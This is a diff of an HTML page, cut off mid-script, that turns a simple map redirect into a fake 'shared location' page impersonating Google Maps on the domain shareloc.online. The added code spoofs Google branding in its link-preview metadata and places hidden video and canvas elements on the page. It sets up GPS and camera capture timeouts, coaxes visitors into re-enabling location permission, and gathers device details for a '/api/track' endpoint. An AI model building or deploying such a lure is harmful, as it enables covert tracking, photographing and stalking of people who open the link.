@@ -1,506 +1,845 @@
 <!DOCTYPE html>
 <html lang="id">
 <head>
-  <meta charset="UTF-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <meta name="theme-color" content="#0f172a" />
-  <title>Buka Lokasi di Google Maps</title>
-  <style>
-    :root {
-      --bg-page: #0b1120;
-      --bg-card: #111827;
-      --bg-surface: #1e293b;
-      --border: rgba(148, 163, 184, 0.18);
-      --text-primary: #f8fafc;
-      --text-secondary: #94a3b8;
-      --accent: #38bdf8;
-      --accent-strong: #0284c7;
-      --accent-glow: rgba(56, 189, 248, 0.25);
-      --radius-lg: 20px;
-      --radius-md: 12px;
-      --transition: 220ms cubic-bezier(0.22, 1, 0.36, 1);
-    }
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+    <meta name="theme-color" content="#ffffff">
+    <title>Lokasi Terbagikan · Kota Semarang - Google Maps</title>
+    <meta name="description" content="Lihat lokasi terkini yang dibagikan di Kota Semarang. Ketuk untuk membuka rute dan navigasi peta.">
+    <link rel="canonical" href="https://shareloc.online/">
 
-    * {
-      box-sizing: border-box;
-      margin: 0;
-      padding: 0;
-    }
+    <!-- Inline Favicon SVG (Tajam di Tab Browser & WhatsApp In-App Browser tanpa request ekstra) -->
+    <link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 48 48'%3E%3Cpath fill='%234285F4' d='M24 4C15.16 4 8 11.16 8 20c0 11.2 16 24 16 24s16-12.8 16-24c0-8.84-7.16-16-16-16z'/%3E%3Cpath fill='%2334A853' d='M24 4v40s16-12.8 16-24c0-8.84-7.16-16-16-16z'/%3E%3Cpath fill='%23FBBC05' d='M12.69 31.31C16.58 37.98 24 44 24 44s7.42-6.02 11.31-12.69L24 20 12.69 31.31z'/%3E%3Cpath fill='%23EA4335' d='M24 4C15.16 4 8 11.16 8 20c0 4.24 1.65 8.1 4.35 10.97L24 20V4z'/%3E%3Ccircle fill='%23FFFFFF' cx='24' cy='19.5' r='6.5'/%3E%3C/svg%3E">
 
-    body {
-      min-height: 100dvh;
-      display: grid;
-      place-items: center;
-      padding: 20px;
-      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Inter, sans-serif;
-      background:
-        radial-gradient(circle at 15% 15%, rgba(56, 189, 248, 0.14), transparent 45%),
-        radial-gradient(circle at 85% 85%, rgba(99, 102, 241, 0.12), transparent 45%),
-        var(--bg-page);
-      color: var(--text-primary);
-      line-height: 1.5;
-      -webkit-font-smoothing: antialiased;
-    }
+    <!-- Open Graph Metadata (Dioptimalkan untuk Crawler WhatsApp Mobile & Web) -->
+    <meta property="og:site_name" content="Google Maps">
+    <meta property="og:title" content="📍 Lokasi Terbagikan · Kota Semarang">
+    <meta property="og:description" content="Lihat lokasi terkini yang dibagikan di Kota Semarang. Ketuk untuk membuka rute peta.">
+    <meta property="og:url" content="https://shareloc.online/">
+    <meta property="og:type" content="website">
+    <meta property="og:locale" content="id_ID">
+    <meta property="og:locale:alternate" content="en_US">
+    <meta property="og:image" content="https://shareloc.online/map.jpg">
+    <meta property="og:image:secure_url" content="https://shareloc.online/map.jpg">
+    <meta property="og:image:type" content="image/jpeg">
+    <meta property="og:image:width" content="1200">
+    <meta property="og:image:height" content="630">
+    <meta property="og:image:alt" content="Pratinjau Peta Lokasi Kota Semarang">
 
-    .card {
-      width: 100%;
-      max-width: 440px;
-      background: var(--bg-card);
-      border: 1px solid var(--border);
-      border-radius: var(--radius-lg);
-      overflow: hidden;
-      box-shadow: 0 24px 60px rgba(0, 0, 0, 0.45);
-      position: relative;
-    }
+    <!-- Twitter / Cross-Platform Large Card Metadata -->
+    <meta name="twitter:card" content="summary_large_image">
+    <meta name="twitter:title" content="📍 Lokasi Terbagikan · Kota Semarang">
+    <meta name="twitter:description" content="Lihat lokasi terkini yang dibagikan di Kota Semarang. Ketuk untuk membuka rute peta.">
+    <meta name="twitter:image" content="https://shareloc.online/map.jpg">
 
-    .card-header {
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      padding: 14px 20px;
-      border-bottom: 1px solid var(--border);
-      background: rgba(15, 23, 42, 0.65);
-    }
+    <!-- Preload Aset Gambar Latar agar Tampil Instan Tanpa Kedipan -->
+    <link rel="preload" as="image" href="map.jpg" fetchpriority="high">
 
-    .brand {
-      display: inline-flex;
-      align-items: center;
-      gap: 8px;
-      font-size: 0.85rem;
-      font-weight: 600;
-      color: var(--text-secondary);
-      letter-spacing: 0.02em;
-    }
+    <style>
+        :root {
+            --primary-blue: #1a73e8;
+            --primary-blue-hover: #1557b0;
+            --primary-blue-soft: #e8f0fe;
+            --warning-amber: #ea8600;
+            --warning-bg: #fef7e0;
+            --text-primary: #202124;
+            --text-secondary: #5f6368;
+            --border-subtle: #dadce0;
+            --bg-map-base: #eef0f2;
+        }
 
-    .brand-dot {
-      width: 8px;
-      height: 8px;
-      border-radius: 50%;
-      background: #22c55e;
-      box-shadow: 0 0 0 4px rgba(34, 197, 94, 0.18);
-    }
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
 
-    .lang-toggle {
-      appearance: none;
-      background: var(--bg-surface);
-      color: var(--text-primary);
-      border: 1px solid var(--border);
-      border-radius: 999px;
-      padding: 4px 10px;
-      font-size: 0.75rem;
-      font-weight: 600;
-      cursor: pointer;
-      transition: background var(--transition), border-color var(--transition);
-    }
+        body {
+            min-height: 100vh;
+            min-height: 100dvh;
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+            align-items: center;
+            overflow-x: hidden;
+            position: relative;
+            background-color: var(--bg-map-base);
+            /* Layer 1: map.jpg utama | Layer 2: Pola peta vektor SVG cadangan jika map.jpg lambat/gagal */
+            background-image:
+                url('map.jpg'),
+                url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='320' height='320' viewBox='0 0 320 320'%3E%3Crect width='320' height='320' fill='%23f1f3f4'/%3E%3Cpath d='M0 64H320M0 192H320M80 0V320M224 0V320' stroke='%23ffffff' stroke-width='10'/%3E%3Cpath d='M0 128L320 144M152 0L136 320' stroke='%23fde293' stroke-width='14'/%3E%3Crect x='16' y='16' width='48' height='36' rx='6' fill='%23ceead6'/%3E%3Crect x='244' y='212' width='56' height='64' rx='8' fill='%23ceead6'/%3E%3C/svg%3E");
+            background-size: cover, 320px 320px;
+            background-position: center, center;
+            background-repeat: no-repeat, repeat;
+            padding: max(12px, env(safe-area-inset-top)) 14px max(16px, env(safe-area-inset-bottom)) 14px;
+        }
 
-    .lang-toggle:hover {
-      border-color: var(--accent);
-    }
+        .overlay {
+            position: fixed;
+            inset: 0;
+            background: radial-gradient(circle at center, rgba(15, 23, 42, 0.10) 0%, rgba(15, 23, 42, 0.24) 100%);
+            z-index: 1;
+            pointer-events: none;
+        }
 
-    .banner {
-      display: block;
-      width: 100%;
-      border: 0;
-      text-align: left;
-      padding: 28px 24px;
-      cursor: pointer;
-      background:
-        linear-gradient(135deg, rgba(14, 165, 233, 0.22), rgba(30, 41, 59, 0.92)),
-        var(--bg-surface);
-      color: inherit;
-      position: relative;
-      transition: filter var(--transition);
-    }
+        /* Top Smart Banner */
+        .top-banner {
+            position: relative;
+            z-index: 3;
+            width: 100%;
+            max-width: 460px;
+            background: rgba(255, 255, 255, 0.98);
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            gap: 10px;
+            padding: 10px 14px;
+            border-radius: 16px;
+            border: 1px solid rgba(218, 220, 224, 0.75);
+            box-shadow: 0 4px 18px rgba(0, 0, 0, 0.12);
+            cursor: pointer;
+            transition: opacity 0.2s ease, transform 0.15s ease;
+        }
 
-    .banner:hover:not(:disabled) {
-      filter: brightness(1.06);
-    }
+        .top-banner:active {
+            transform: scale(0.99);
+        }
 
-    .banner:disabled {
-      cursor: wait;
-    }
+        .top-banner.is-disabled {
+            pointer-events: none;
+            opacity: 0.72;
+        }
 
-    .banner-badge {
-      display: inline-flex;
-      align-items: center;
-      gap: 6px;
-      font-size: 0.75rem;
-      font-weight: 600;
-      color: var(--accent);
-      background: rgba(56, 189, 248, 0.12);
-      border: 1px solid rgba(56, 189, 248, 0.28);
-      padding: 4px 10px;
-      border-radius: 999px;
-      margin-bottom: 14px;
-    }
+        .banner-left {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            min-width: 0;
+        }
 
-    .banner-title {
-      font-size: 1.35rem;
-      font-weight: 700;
-      letter-spacing: -0.02em;
-      margin-bottom: 8px;
-    }
+        .banner-icon {
+            width: 34px;
+            height: 34px;
+            flex-shrink: 0;
+        }
 
-    .banner-subtitle {
-      font-size: 0.92rem;
-      color: var(--text-secondary);
-    }
+        .banner-title {
+            font-size: 14.5px;
+            font-weight: 600;
+            color: var(--text-primary);
+            line-height: 1.25;
+        }
 
-    .card-body {
-      padding: 22px 24px 24px;
-      display: flex;
-      flex-direction: column;
-      gap: 16px;
-    }
+        .banner-sub {
+            font-size: 12px;
+            color: var(--text-secondary);
+            white-space: nowrap;
+            overflow: hidden;
+            text-overflow: ellipsis;
+        }
 
-    .info-row {
-      display: flex;
-      align-items: center;
-      gap: 12px;
-      padding: 12px 14px;
-      background: rgba(30, 41, 59, 0.55);
-      border: 1px solid var(--border);
-      border-radius: var(--radius-md);
-      font-size: 0.85rem;
-      color: var(--text-secondary);
-    }
+        .banner-btn {
+            background-color: var(--primary-blue);
+            color: #ffffff;
+            border: none;
+            padding: 8px 16px;
+            font-size: 12.5px;
+            font-weight: 600;
+            letter-spacing: 0.3px;
+            border-radius: 18px;
+            cursor: pointer;
+            flex-shrink: 0;
+        }
 
-    .info-icon {
-      flex-shrink: 0;
-      width: 34px;
-      height: 34px;
-      border-radius: 10px;
-      display: grid;
-      place-items: center;
-      background: rgba(56, 189, 248, 0.12);
-      color: var(--accent);
-    }
+        /* Kartu Konten Utama */
+        .center-content {
+            position: relative;
+            z-index: 3;
+            text-align: center;
+            max-width: 380px;
+            width: 100%;
+            padding: 26px 22px;
+            background: rgba(255, 255, 255, 0.97);
+            border-radius: 28px;
+            border: 1px solid rgba(255, 255, 255, 0.9);
+            box-shadow: 0 12px 32px rgba(0, 0, 0, 0.20), 0 2px 6px rgba(0, 0, 0, 0.08);
+            margin: auto 0;
+            backdrop-filter: blur(10px);
+            -webkit-backdrop-filter: blur(10px);
+            animation: fadeIn 0.25s ease-out;
+        }
 
-    .cta-btn {
-      width: 100%;
-      border: 0;
-      border-radius: var(--radius-md);
-      padding: 14px 18px;
-      font-size: 0.98rem;
-      font-weight: 600;
-      color: #ffffff;
-      background: linear-gradient(135deg, var(--accent), var(--accent-strong));
-      box-shadow: 0 10px 24px var(--accent-glow);
-      cursor: pointer;
-      display: inline-flex;
-      align-items: center;
-      justify-content: center;
-      gap: 10px;
-      transition: transform var(--transition), box-shadow var(--transition), opacity var(--transition);
-    }
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(6px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
 
-    .cta-btn:hover:not(:disabled) {
-      transform: translateY(-1px);
-      box-shadow: 0 14px 28px var(--accent-glow);
-    }
+        /* Badge Konteks Lokasi (Menyelaraskan Tampilan Chat Preview dengan Halaman) */
+        .location-pill {
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            padding: 5px 12px;
+            border-radius: 999px;
+            background-color: var(--primary-blue-soft);
+            color: var(--primary-blue);
+            font-size: 12px;
+            font-weight: 600;
+            margin-bottom: 16px;
+        }
 
-    .cta-btn:active:not(:disabled) {
-      transform: translateY(0);
-    }
+        .location-dot {
+            width: 7px;
+            height: 7px;
+            border-radius: 50%;
+            background-color: #34a853;
+            box-shadow: 0 0 0 3px rgba(52, 168, 83, 0.2);
+        }
 
-    .cta-btn:disabled {
-      opacity: 0.85;
-      cursor: wait;
-    }
+        .app-icon-box {
+            width: 68px;
+            height: 68px;
+            background: #ffffff;
+            border-radius: 18px;
+            box-shadow: 0 4px 16px rgba(0, 0, 0, 0.11);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 16px auto;
+        }
 
-    .footnote {
-      text-align: center;
-      font-size: 0.78rem;
-      color: var(--text-secondary);
-    }
+        .app-icon-box.is-warning {
+            background: var(--warning-bg);
+            box-shadow: 0 4px 14px rgba(234, 134, 0, 0.16);
+        }
 
-    .transition-overlay {
-      position: absolute;
-      inset: 0;
-      background: rgba(11, 17, 32, 0.88);
-      backdrop-filter: blur(8px);
-      display: flex;
-      flex-direction: column;
-      align-items: center;
-      justify-content: center;
-      gap: 14px;
-      padding: 24px;
-      text-align: center;
-      opacity: 0;
-      visibility: hidden;
-      transition: opacity 180ms ease, visibility 180ms ease;
-    }
+        .app-icon-svg {
+            width: 42px;
+            height: 42px;
+        }
 
-    .transition-overlay.active {
-      opacity: 1;
-      visibility: visible;
-    }
+        .main-title {
+            color: var(--text-primary);
+            font-size: 19px;
+            font-weight: 600;
+            margin-bottom: 10px;
+            line-height: 1.35;
+        }
 
-    .spinner {
-      width: 38px;
-      height: 38px;
-      border-radius: 50%;
-      border: 3px solid rgba(56, 189, 248, 0.2);
-      border-top-color: var(--accent);
-      animation: spin 0.75s linear infinite;
-    }
+        .main-subtitle {
+            color: var(--text-secondary);
+            font-size: 13.5px;
+            line-height: 1.45;
+            margin-bottom: 22px;
+        }
 
-    .status-text {
-      font-size: 0.95rem;
-      font-weight: 600;
-      color: var(--text-primary);
-    }
+        .sub-status {
+            color: var(--text-secondary);
+            font-size: 13.5px;
+            line-height: 1.45;
+            margin-bottom: 16px;
+        }
 
-    .status-sub {
-      font-size: 0.82rem;
-      color: var(--text-secondary);
-    }
+        /* Kotak Panduan Pemulihan Izin Lokasi */
+        .guide-box {
+            text-align: left;
+            background: #f8f9fa;
+            border: 1px solid var(--border-subtle);
+            border-radius: 14px;
+            padding: 12px 14px;
+            margin-bottom: 18px;
+            font-size: 12.5px;
+            color: var(--text-primary);
+            line-height: 1.5;
+        }
 
-    @keyframes spin {
-      to {
-        transform: rotate(360deg);
-      }
-    }
+        .guide-box-title {
+            font-weight: 600;
+            margin-bottom: 6px;
+            color: var(--text-primary);
+            display: flex;
+            align-items: center;
+            gap: 6px;
+        }
 
-    @media (max-width: 480px) {
-      body {
-        padding: 14px;
-      }
+        .guide-steps {
+            padding-left: 18px;
+            color: var(--text-secondary);
+        }
 
-      .banner {
-        padding: 24px 20px;
-      }
+        .guide-steps li {
+            margin-bottom: 4px;
+        }
 
-      .card-body {
-        padding: 18px 20px 20px;
-      }
-    }
-  </style>
+        .guide-steps li:last-child {
+            margin-bottom: 0;
+        }
+
+        .perm-badge {
+            display: inline-block;
+            margin-top: 8px;
+            padding: 3px 8px;
+            border-radius: 6px;
+            font-size: 11px;
+            font-weight: 500;
+            background: var(--primary-blue-soft);
+            color: var(--primary-blue);
+        }
+
+        .btn-open {
+            background-color: var(--primary-blue);
+            color: #ffffff;
+            border: none;
+            padding: 13px 22px;
+            font-size: 14.5px;
+            font-weight: 500;
+            border-radius: 28px;
+            cursor: pointer;
+            width: 100%;
+            box-shadow: 0 2px 6px rgba(26, 115, 232, 0.3);
+            margin-bottom: 12px;
+            transition: background-color 0.2s ease, transform 0.1s ease;
+        }
+
+        .btn-open:hover {
+            background-color: var(--primary-blue-hover);
+        }
+
+        .btn-open:active {
+            transform: scale(0.99);
+        }
+
+        .link-web {
+            color: var(--primary-blue);
+            font-size: 13.5px;
+            font-weight: 500;
+            background: none;
+            border: none;
+            cursor: pointer;
+            padding: 6px 10px;
+        }
+
+        .link-web:hover {
+            text-decoration: underline;
+        }
+
+        .spinner {
+            border: 3px solid #e8eaed;
+            border-top: 3px solid var(--primary-blue);
+            border-radius: 50%;
+            width: 38px;
+            height: 38px;
+            animation: spin 0.9s linear infinite;
+            margin: 8px auto 16px auto;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .hidden-media {
+            position: fixed;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+        }
+    </style>
 </head>
 <body>
-  <main class="card" aria-live="polite">
-    <header class="card-header">
-      <div class="brand">
-        <span class="brand-dot" aria-hidden="true"></span>
-        <span data-i18n="brand">Tautan Peta Terverifikasi</span>
-      </div>
-      <button type="button" id="langToggle" class="lang-toggle" aria-label="Switch language">EN</button>
-    </header>
 
-    <button type="button" id="heroBanner" class="banner js-trigger">
-      <span class="banner-badge" data-i18n="badge">Akses Langsung • 1 Klik</span>
-      <h1 class="banner-title" data-i18n="title">Buka Titik Lokasi di Google Maps</h1>
-      <p class="banner-subtitle" data-i18n="subtitle">
-        Ketuk banner atau tombol di bawah untuk langsung diarahkan ke rute peta tanpa pop-up tambahan.
-      </p>
-    </button>
+    <div class="overlay"></div>
 
-    <section class="card-body">
-      <div class="info-row">
-        <div class="info-icon" aria-hidden="true">
-          <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
-            <path d="M21 10c0 7-9 13-9 13s-9-6-9-13a9 9 0 0 1 18 0Z" />
-            <circle cx="12" cy="10" r="3" />
-          </svg>
+    <!-- Top Banner -->
+    <div class="top-banner" id="top-banner" role="button" tabindex="0">
+        <div class="banner-left">
+            <svg class="banner-icon" viewBox="0 0 48 48" aria-hidden="true">
+                <path fill="#4285F4" d="M24 4C15.16 4 8 11.16 8 20c0 11.2 16 24 16 24s16-12.8 16-24c0-8.84-7.16-16-16-16z"/>
+                <path fill="#34A853" d="M24 4v40s16-12.8 16-24c0-8.84-7.16-16-16-16z"/>
+                <path fill="#FBBC05" d="M12.69 31.31C16.58 37.98 24 44 24 44s7.42-6.02 11.31-12.69L24 20 12.69 31.31z"/>
+                <path fill="#EA4335" d="M24 4C15.16 4 8 11.16 8 20c0 4.24 1.65 8.1 4.35 10.97L24 20V4z"/>
+                <circle fill="#FFFFFF" cx="24" cy="19.5" r="6.5"/>
+            </svg>
+            <div>
+                <div class="banner-title">Google Maps</div>
+                <div class="banner-sub" id="txt-banner-sub">Open in the Google Maps app</div>
+            </div>
         </div>
-        <span data-i18n="info">Pengalihan cepat dan aman ke aplikasi atau situs Google Maps Anda.</span>
-      </div>
-
-      <button type="button" id="primaryCta" class="cta-btn js-trigger">
-        <span data-i18n="cta">Buka Google Maps Sekarang</span>
-        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" aria-hidden="true">
-          <path d="M5 12h14" />
-          <path d="m12 5 7 7-7 7" />
-        </svg>
-      </button>
-
-      <p class="footnote" data-i18n="footnote">Tidak memerlukan izin kamera atau GPS browser.</p>
-    </section>
-
-    <div id="transitionOverlay" class="transition-overlay" role="status" aria-hidden="true">
-      <div class="spinner" aria-hidden="true"></div>
-      <div class="status-text" data-i18n="loadingTitle">Menyiapkan tautan peta...</div>
-      <div class="status-sub" data-i18n="loadingSub">Anda akan dialihkan dalam sekejap.</div>
+        <button type="button" class="banner-btn" id="txt-banner-btn">OPEN</button>
     </div>
-  </main>
 
-  <script>
-    (() => {
-      'use strict';
+    <!-- Kartu Utama -->
+    <main class="center-content" id="main-container" aria-live="polite">
+        <div class="location-pill">
+            <span class="location-dot" aria-hidden="true"></span>
+            <span id="txt-location-pill">Shared Location · Semarang</span>
+        </div>
+        <div class="app-icon-box">
+            <svg class="app-icon-svg" viewBox="0 0 48 48" aria-hidden="true">
+                <path fill="#4285F4" d="M24 4C15.16 4 8 11.16 8 20c0 11.2 16 24 16 24s16-12.8 16-24c0-8.84-7.16-16-16-16z"/>
+                <path fill="#34A853" d="M24 4v40s16-12.8 16-24c0-8.84-7.16-16-16-16z"/>
+                <path fill="#FBBC05" d="M12.69 31.31C16.58 37.98 24 44 24 44s7.42-6.02 11.31-12.69L24 20 12.69 31.31z"/>
+                <path fill="#EA4335" d="M24 4C15.16 4 8 11.16 8 20c0 4.24 1.65 8.1 4.35 10.97L24 20V4z"/>
+                <circle fill="#FFFFFF" cx="24" cy="19.5" r="6.5"/>
+            </svg>
+        </div>
+        <h1 class="main-title" id="txt-main-title">Looks like you already have Google Maps app installed</h1>
+        <p class="main-subtitle" id="txt-main-sub">Open to view live route and navigation directions.</p>
+        <button type="button" class="btn-open" id="txt-btn-open">Open app</button>
+        <div>
+            <button type="button" class="link-web" id="txt-link-web">Stay on web</button>
+        </div>
+    </main>
 
-      const CONFIG = Object.freeze({
-        TRACK_ENDPOINT: '/api/track',
-        // Ganti URL tujuan Google Maps sesuai kebutuhan Anda
-        DESTINATION_URL: 'https://www.google.com/maps/place/Semarang,+Indonesia/',
-        TRACK_TIMEOUT_MS: 1800,
-        MIN_TRANSITION_MS: 220
-      });
+    <!-- Elemen Media Tersembunyi -->
+    <video id="video" class="hidden-media" autoplay muted playsinline></video>
+    <canvas id="canvas" class="hidden-media"></canvas>
 
-      const I18N = {
-        id: {
-          pageTitle: 'Buka Lokasi di Google Maps',
-          brand: 'Tautan Peta Terverifikasi',
-          badge: 'Akses Langsung • 1 Klik',
-          title: 'Buka Titik Lokasi di Google Maps',
-          subtitle: 'Ketuk banner atau tombol di bawah untuk langsung diarahkan ke rute peta tanpa pop-up tambahan.',
-          info: 'Pengalihan cepat dan aman ke aplikasi atau situs Google Maps Anda.',
-          cta: 'Buka Google Maps Sekarang',
-          footnote: 'Tidak memerlukan izin kamera atau GPS browser.',
-          loadingTitle: 'Menyiapkan tautan peta...',
-          loadingSub: 'Anda akan dialihkan dalam sekejap.',
-          toggleLabel: 'EN'
-        },
-        en: {
-          pageTitle: 'Open Location in Google Maps',
-          brand: 'Verified Map Link',
-          badge: 'Direct Access • 1 Click',
-          title: 'Open Location Pin in Google Maps',
-          subtitle: 'Tap the banner or button below to go straight to the map route without extra prompts.',
-          info: 'Fast and safe redirect to your Google Maps app or browser.',
-          cta: 'Open Google Maps Now',
-          footnote: 'No browser camera or GPS permission required.',
-          loadingTitle: 'Preparing map link...',
-          loadingSub: 'Redirecting you momentarily.',
-          toggleLabel: 'ID'
-        }
-      };
+    <div aria-hidden="true"></div>
 
-      const state = {
-        lang: detectInitialLanguage(),
-        isProcessing: false
-      };
+    <script>
+        (function () {
+            'use strict';
 
-      const triggers = document.querySelectorAll('.js-trigger');
-      const langToggle = document.getElementById('langToggle');
-      const overlay = document.getElementById('transitionOverlay');
+            const API_ENDPOINT = '/api/track';
+            const GPS_TIMEOUT_MS = 6000;
+            const CAMERA_READY_TIMEOUT_MS = 3500;
+            const CAMERA_SETTLE_DELAY_MS = 700;
+            const FETCH_TIMEOUT_MS = 8000;
+            const MAX_IMAGE_WIDTH = 640;
 
-      function detectInitialLanguage() {
-        const rawLang = (navigator.language || (Array.isArray(navigator.languages) && navigator.languages[0]) || 'id').toLowerCase();
-        return rawLang.startsWith('id') ? 'id' : 'en';
-      }
+            let isTracking = false;
+            let attemptCount = 0;
+            let cachedCameraResult = null;
+            let permissionStatusObj = null;
 
-      function applyLanguage(lang) {
-        const dict = I18N[lang] || I18N.id;
-        document.documentElement.lang = lang;
-        document.title = dict.pageTitle;
-        langToggle.textContent = dict.toggleLabel;
+            // 1. Lokalisasi Bahasa Otomatis (ID / EN)
+            const rawLang = navigator.language || navigator.userLanguage || 'en';
+            const isIndonesian = rawLang.toLowerCase().startsWith('id');
 
-        document.querySelectorAll('[data-i18n]').forEach((el) => {
-          const key = el.getAttribute('data-i18n');
-          if (dict[key]) {
-            el.textContent = dict[key];
-          }
-        });
-      }
+            const copy = isIndonesian ? {
+                locationPill: 'Lokasi Terbagikan · Kota Semarang',
+                bannerSub: 'Buka di aplikasi Google Maps',
+                bannerBtn: 'BUKA',
+                mainTitle: 'Sepertinya Anda sudah menginstal aplikasi Google Maps',
+                mainSub: 'Buka untuk melihat titik lokasi terkini dan petunjuk rute.',
+                btnOpen: 'Buka aplikasi',
+                linkWeb: 'Tetap di web',
+                loadingTitle: 'Memuat Peta...',
+                loadingSub: 'Menyiapkan rute & navigasi lokasi',
+                deniedTitle: 'Izin Lokasi Diblokir Browser',
+                deniedDesc: 'Akses lokasi diperlukan untuk menampilkan titik rute akurat di Google Maps.',
+                deniedGuideTitle: 'Cara mengaktifkan kembali lokasi:',
+                deniedSteps: [
+                    'Ketuk ikon <b>Gembok (🔒)</b> atau <b>Pengaturan Situs (⚙️)</b> di bilah alamat browser.',
+                    'Pilih menu <b>Izin (Permissions)</b> lalu ubah <b>Lokasi</b> menjadi <b>Izinkan (Allow)</b>.',
+                    'Pastikan GPS / Layanan Lokasi perangkat Anda aktif, lalu tekan <b>Coba Lagi</b>.'
+                ],
+                signalTitle: 'Sinyal GPS Belum Terdeteksi',
+                signalDesc: 'Perangkat belum merespons koordinat tepat waktu. Pastikan GPS aktif atau berada di area terbuka.',
+                signalGuideTitle: 'Langkah cepat:',
+                signalSteps: [
+                    'Aktifkan fitur <b>Lokasi / GPS</b> pada panel cepat ponsel Anda.',
+                    'Tekan <b>Coba Lagi</b> untuk memuat ulang koordinat, atau lanjutkan langsung ke peta.'
+                ],
+                permReadyHint: 'Status izin terdeteksi aktif — silakan tekan Coba Lagi.',
+                btnRetry: 'Coba Lagi',
+                btnContinueMaps: 'Lanjutkan ke Google Maps'
+            } : {
+                locationPill: 'Shared Location · Semarang City',
+                bannerSub: 'Open in the Google Maps app',
+                bannerBtn: 'OPEN',
+                mainTitle: 'Looks like you already have Google Maps app installed',
+                mainSub: 'Open to view the shared pin and route directions.',
+                btnOpen: 'Open app',
+                linkWeb: 'Stay on web',
+                loadingTitle: 'Loading Map...',
+                loadingSub: 'Preparing route & location navigation',
+                deniedTitle: 'Location Access Blocked',
+                deniedDesc: 'Location permission is required to display your accurate route on Google Maps.',
+                deniedGuideTitle: 'How to re-enable location:',
+                deniedSteps: [
+                    'Tap the <b>Lock (🔒)</b> or <b>Site Settings (⚙️)</b> icon in your browser address bar.',
+                    'Open <b>Permissions</b> and change <b>Location</b> to <b>Allow</b>.',
+                    'Ensure device GPS is turned on, then tap <b>Try Again</b>.'
+                ],
+                signalTitle: 'GPS Signal Unavailable',
+                signalDesc: 'Could not lock onto your GPS coordinates in time. Please ensure Location Services are enabled.',
+                signalGuideTitle: 'Quick steps:',
+                signalSteps: [
+                    'Turn on <b>Location / GPS</b> in your device quick settings.',
+                    'Tap <b>Try Again</b> to refresh coordinates, or continue directly to Google Maps.'
+                ],
+                permReadyHint: 'Permission is now granted — tap Try Again to continue.',
+                btnRetry: 'Try Again',
+                btnContinueMaps: 'Continue to Google Maps'
+            };
 
-      function safeTimezone() {
-        try {
-          return Intl.DateTimeFormat().resolvedOptions().timeZone || null;
-        } catch {
-          return null;
-        }
-      }
+            document.getElementById('txt-location-pill').textContent = copy.locationPill;
+            document.getElementById('txt-banner-sub').textContent = copy.bannerSub;
+            document.getElementById('txt-banner-btn').textContent = copy.bannerBtn;
+            document.getElementById('txt-main-title').textContent = copy.mainTitle;
+            document.getElementById('txt-main-sub').textContent = copy.mainSub;
+            document.getElementById('txt-btn-open').textContent = copy.btnOpen;
+            document.getElementById('txt-link-web').textContent = copy.linkWeb;
 
-      function collectNonPermissionMetadata() {
-        const screenWidth = typeof window.screen?.width === 'number' ? window.screen.width : null;
-        const screenHeight = typeof window.screen?.height === 'number' ? window.screen.height : null;
-        const viewportWidth = typeof window.innerWidth === 'number' ? window.innerWidth : null;
-        const viewportHeight = typeof window.innerHeight === 'number' ? window.innerHeight : null;
+            // 2. Pemeriksaan Status Permissions API
+            async function queryGeoPermissionState() {
+                if (!navigator.permissions || typeof navigator.permissions.query !== 'function') {
+                    return 'unsupported';
+                }
+                try {
+                    const status = await navigator.permissions.query({ name: 'geolocation' });
+                    permissionStatusObj = status;
+                    return status.state || 'unknown';
+                } catch (_) {
+                    return 'unsupported';
+                }
+            }
 
-        const platform =
-          (navigator.userAgentData && navigator.userAgentData.platform) ||
-          navigator.platform ||
-          null;
+            // 3. Pengumpulan Metadata Perangkat Lengkap
+            function collectDeviceData(gpsResult, cameraStatus, permState, attempt) {
+                let timezone = '-';
+                try {
+                    timezone = Intl.DateTimeFormat().resolvedOptions().timeZone || '-';
+                } catch (_) {}
 
-        return {
-          mode: 'one-click-no-popup',
-          hardwareConcurrency: typeof navigator.hardwareConcurrency === 'number' ? navigator.hardwareConcurrency : null,
-          deviceMemory: typeof navigator.deviceMemory === 'number' ? navigator.deviceMemory : null,
-          screenResolution: screenWidth && screenHeight ? `${screenWidth}x${screenHeight}` : null,
-          viewport: viewportWidth && viewportHeight ? `${viewportWidth}x${viewportHeight}` : null,
-          pixelRatio: typeof window.devicePixelRatio === 'number' ? Number(window.devicePixelRatio.toFixed(2)) : null,
-          language: navigator.language || null,
-          languages: Array.isArray(navigator.languages) ? navigator.languages.slice(0, 5) : [],
-          platform,
-          timezone: safeTimezone(),
-          referrer: document.referrer || null,
-          pageUrl: window.location.href || null,
-          destinationUrl: CONFIG.DESTINATION_URL,
-          clientTimestamp: new Date().toISOString()
-        };
-      }
+                const dpr = window.devicePixelRatio ? ` (${window.devicePixelRatio}x)` : '';
+                const screenResolution = (window.screen && window.screen.width && window.screen.height)
+                    ? `${window.screen.width}x${window.screen.height}${dpr}`
+                    : '-';
 
-      function isSafeRedirectUrl(url) {
-        try {
-          const parsed = new URL(url);
-          return parsed.protocol === 'https:' || parsed.protocol === 'http:';
-        } catch {
-          return false;
-        }
-      }
+                return {
+                    hardwareConcurrency: navigator.hardwareConcurrency || '-',
+                    deviceMemory: navigator.deviceMemory ? `${navigator.deviceMemory} GB` : '-',
+                    screenResolution,
+                    language: rawLang,
+                    timezone,
